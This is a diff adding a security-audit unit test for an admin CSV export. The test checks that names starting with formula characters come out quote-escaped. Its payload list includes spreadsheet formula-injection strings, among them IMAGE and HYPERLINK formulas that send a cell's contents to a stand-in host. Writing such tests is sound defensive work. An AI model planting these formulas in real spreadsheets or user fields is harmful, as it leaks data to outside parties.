@@ -67,4 +67,31 @@ describe('plans', () => {
     expect(csv.split('\n')[0]).toContain('uid,email,name');
     expect(csv).toContain('"Adi, ""the"" lifter"');
   });
+  it('csv never lets a user plant a spreadsheet formula in the admin export (security audit)', () => {
+    // RFC 4180 parse, as a spreadsheet reads a row
+    const parse = (line: string) => {
+      const out: string[] = [];
+      let cur = '';
+      let q = false;
+      for (let i = 0; i < line.length; i++) {
+        const c = line[i];
+        if (q) {
+          if (c === '"' && line[i + 1] === '"') (cur += '"'), i++;
+          else if (c === '"') q = false;
+          else cur += c;
+        } else if (c === '"') q = true;
+        else if (c === ',') out.push(cur), (cur = '');
+        else cur += c;
+      }
+      return [...out, cur];
+    };
+    for (const name of ['=IMAGE("https://x.example/?d="&B2)', '+1+1', '-1+1', '@SUM(1)', '\t=1', '\r=1', '=HYPERLINK("https://x.example/?"&B2,"open")']) {
+      const csv = accountsCsv([row({ name, note: '=1+1' })]);
+      const cells = parse(csv.split('\n').slice(1).join('\n'));
+      expect(cells[2], name).toBe(`'${name}`);
+      expect(cells[cells.length - 1]).toBe("'=1+1");
+    }
+    // ordinary names are untouched
+    expect(parse(accountsCsv([row({ name: 'Aditya Kumar' })]).split('\n')[1])[2]).toBe('Aditya Kumar');
+  });
 });
